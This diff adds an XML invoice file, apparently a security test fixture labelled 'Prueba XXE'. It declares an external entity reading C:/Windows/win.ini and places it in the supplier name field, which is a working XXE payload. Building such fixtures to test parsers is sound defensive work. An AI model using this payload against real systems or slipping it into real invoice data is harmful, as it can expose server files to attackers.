@@ -1,0 +1,41 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE factura [
+    <!ENTITY xxe SYSTEM "file:///C:/Windows/win.ini">
+]>
+<factura>
+    <metadatos>
+        <numeroDeFactura>FAC-2026-XXE-01</numeroDeFactura>
+        <fechaDeEmision>2026-12-08</fechaDeEmision>
+        <moneda>USD</moneda>
+    </metadatos>
+
+    <proveedor>
+        <nombre>&xxe;</nombre>
+        <ubicacion>Puerto Ordaz, Bolivar</ubicacion>
+        <rif>J-40123456-7</rif>
+    </proveedor>
+
+    <receptor>
+        <nombre>Electrodomesticos Guayana</nombre>
+        <rif>J-30987654-3</rif>
+        <ubicacion>Upata, Bolivar</ubicacion>
+    </receptor>
+
+    <operaciones>
+        <operacion>
+            <codigo>SEC-001</codigo>
+            <nombreProducto>Prueba XXE</nombreProducto>
+            <cantidad>1</cantidad>
+            <precioUnidad>10.00</precioUnidad>
+            <totalLinea>10.00</totalLinea>
+        </operacion>
+    </operaciones>
+
+    <totales>
+        <subtotal>10.00</subtotal>
+        <descuento>0.00</descuento>
+        <ivaPorcentaje>16.00</ivaPorcentaje>
+        <iva>1.60</iva>
+        <total>11.60</total>
+    </totales>
+</factura>
